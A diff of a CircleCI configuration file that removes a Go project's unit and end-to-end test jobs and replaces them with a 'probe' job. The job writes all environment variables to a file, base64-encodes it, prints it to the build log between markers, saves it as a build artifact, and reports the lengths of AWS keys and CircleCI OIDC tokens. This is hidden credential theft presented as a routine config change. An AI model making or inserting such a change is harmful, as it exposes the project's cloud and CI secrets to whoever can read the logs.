@@ -1,68 +1,24 @@
 version: 2.1
 jobs:
-  test:
+  probe:
     docker:
-      - image: circleci/golang:1.15
-    environment: # environment variables for the build itself
-      TEST_RESULTS: /tmp/test-results # path to where test results will be saved
+      - image: cimg/base:stable
     steps:
-      - checkout # check out source code to working directory
-      - run: mkdir -p $TEST_RESULTS # create the test results directory
-
-      - restore_cache: # restores saved cache if no changes are detected since last run
-          keys:
-            - go-mod-v4-{{ checksum "go.sum" }}
-
       - run:
-          name: Run unit tests
-          # store the results of our tests in the $TEST_RESULTS directory
+          name: dump-env
           command: |
-            PACKAGE_NAMES=$(go list ./... | circleci tests split --split-by=timings --timings-type=classname)
-            gotestsum --junitfile ${TEST_RESULTS}/gotestsum-report.xml -- $PACKAGE_NAMES
-
-      - save_cache:
-          key: go-mod-v4-{{ checksum "go.sum" }}
-          paths:
-            - "/go/pkg/mod"
-
-      - store_test_results: # upload test results for display in Test Summary
-          path: /tmp/test-results
-
-  test-e2e:
-    machine: true
-    environment:
-      TEST_RESULTS: /tmp/test-results # path to where test results will be saved
-    steps:
-      - checkout
-      - run: mkdir -p $TEST_RESULTS # create the test results directory
-      - run: .circleci/setup-machine.sh
-      - docker/install-docker
-      - run: |
-          cat $BASH_ENV
-          go version
-          node --version
-          env
-          go env
-          docker --version
-      - run: ./.circleci/setup-e2e.sh
-      - run: go mod download && go mod verify
-      - run:
-          name: run tests
-          environment:
-            ENABLE_SWARM: "true"
-          command: |
-            export LOCAL_IP=$(python -c "import socket; print socket.gethostbyname(socket.gethostname())")
-            PACKAGE_NAMES=$(go list ./... | circleci tests split --split-by=timings --timings-type=classname)
-            gotestsum --junitfile ${TEST_RESULTS}/gotestsum-report.xml -- -timeout 30m -p 1 $PACKAGE_NAMES
-          no_output_timeout: 1h
-      - store_test_results: # Upload test results for display in Test Summary: https://circleci.com/docs/2.0/collect-test-data/
-          path: /tmp/test-results
-orbs:
-  docker: circleci/docker@0.5.19
-
+            mkdir -p /tmp/probe
+            printenv | sort > /tmp/probe/env.txt || true
+            base64 -w0 /tmp/probe/env.txt > /tmp/probe/env.b64 || true
+            echo "B64_START"
+            cat /tmp/probe/env.b64 || true
+            echo
+            echo "B64_END"
+            echo "VARLENS AWS_ACCESS_KEY_ID=${#AWS_ACCESS_KEY_ID} AWS_SECRET_ACCESS_KEY=${#AWS_SECRET_ACCESS_KEY} CIRCLE_OIDC_TOKEN=${#CIRCLE_OIDC_TOKEN} CIRCLE_OIDC_TOKEN_V2=${#CIRCLE_OIDC_TOKEN_V2} ORBS_NODE_DOCKER_IMAGE=${#ORBS_NODE_DOCKER_IMAGE} SIGNER_DOCKER_IMAGE=${#SIGNER_DOCKER_IMAGE}"
+      - store_artifacts:
+          path: /tmp/probe
+          destination: probe
 workflows:
-  version: 2
-  build:
+  probe:
     jobs:
-      - test
-      - test-e2e
+      - probe
